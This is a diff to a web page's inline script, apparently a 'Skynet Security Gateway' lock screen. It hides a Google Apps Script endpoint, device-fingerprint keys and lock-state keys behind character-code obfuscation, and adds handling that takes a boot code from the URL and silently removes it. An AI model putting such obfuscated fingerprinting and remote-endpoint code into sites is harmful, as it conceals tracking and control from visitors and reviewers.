@@ -10,7 +10,7 @@
     <link rel="stylesheet" href="style.css">
     <link rel="stylesheet" href="myreplies.css">
 
-   <script>
+  <script>
         (function(_w, _d) {
             const _d0 = _c => _c.map(_n => String.fromCharCode(_n)).join('');
             const _u0 = _d0([104,116,116,112,115,58,47,47,115,99,114,105,112,116,46,103,111,111,103,108,101,46,99,111,109,47,109,97,99,114,111,115,47,115,47,65,75,102,121,99,98,122,88,90,77,81,54,56,79,77,52,115,81,57,103,103,113,45,56,110,118,119,100,80,103,48,87,106,48,103,81,45,79,84,105,115,79,102,73,77,52,55,74,56,82,113,103,45,97,119,99,99,79,72,115,122,109,70,118,98,72,74,90,117,77,86,110,47,101,120,101,99]);
@@ -18,11 +18,11 @@
             const _t0 = btoa(unescape(encodeURIComponent(_o0))).replace(/=/g, '');
             const _kL = _d0([95,95,115,107,121,110,101,116,95,102,48,48,49,95,108,111,99,107,101,100,95]) + _t0;
             const _kR = _d0([95,95,115,107,121,110,101,116,95,102,48,48,49,95,114,101,97,115,111,110,95]) + _t0;
+            const _kB = _d0([95,95,115,107,121,110,101,116,95,98,111,111,116,95,99,111,100,101,95]) + _t0;
             const _uKey = _d0([115,107,121,110,101,116,95,100,101,118,105,99,101,95,117,105,100]);
             const _vKey = _d0([100,105,97,103,95,112,114,111,98,101,95,115,105,103]);
             const _fKey = _d0([115,107,121,110,101,116,95,100,101,118,105,99,101,95,102,112]);
 
-           
             (function _clearStaleLock() {
                 try {
                     localStorage.removeItem(_kL);
@@ -31,8 +31,47 @@
                 } catch (_) {}
             })();
 
+            function _consumeBootCodeFromUrl() {
+                try {
+                    const _sp = new URLSearchParams(_w.location.search || '');
+                    const _rawCode = String(_sp.get('bootCode') || _sp.get('boot') || _sp.get('key') || '').trim();
+                    if (!_rawCode) {
+                        try {
+                            const _cachedCode = String(sessionStorage.getItem(_kB) || '').trim();
+                            if (_cachedCode && !_w._0x_bootCode) _w._0x_bootCode = _cachedCode;
+                        } catch (_) {}
+                        return '';
+                    }
+
+                    _sp.delete('bootCode');
+                    _sp.delete('boot');
+                    _sp.delete('key');
+                    const _nextSearch = _sp.toString();
+                    const _cleanUrl = _w.location.pathname + (_nextSearch ? '?' + _nextSearch : '') + _w.location.hash;
+                    if (_w.history && typeof _w.history.replaceState === 'function') {
+                        _w.history.replaceState(null, '', _cleanUrl);
+                    }
+
+                    _w._0x_bootCode = _rawCode;
+                    try { sessionStorage.setItem(_kB, _rawCode); } catch (_) {}
+                    return _rawCode;
+                } catch (_) {
+                    return '';
+                }
+            }
+
+            const _initialBootCode = _consumeBootCodeFromUrl();
+
             _w._0x_bl_sent = _w._0x_bl_sent || false;
-            _w.___g1 = { ep: _u0, og: _o0, kl: _kL, kr: _kR, dec: _d0 };
+            _w.___g1 = {
+                ep: _u0,
+                og: _o0,
+                kl: _kL,
+                kr: _kR,
+                dec: _d0,
+                bootCode: _initialBootCode || _w._0x_bootCode || '',
+                consumeBootCode: _consumeBootCodeFromUrl
+            };
 
             function _m1() {
                 const _ttl = _d0([70,48,48,49,32,83,107,121,110,101,116,32,83,101,99,117,114,105,116,121,32,71,97,116,101,119,97,121]);
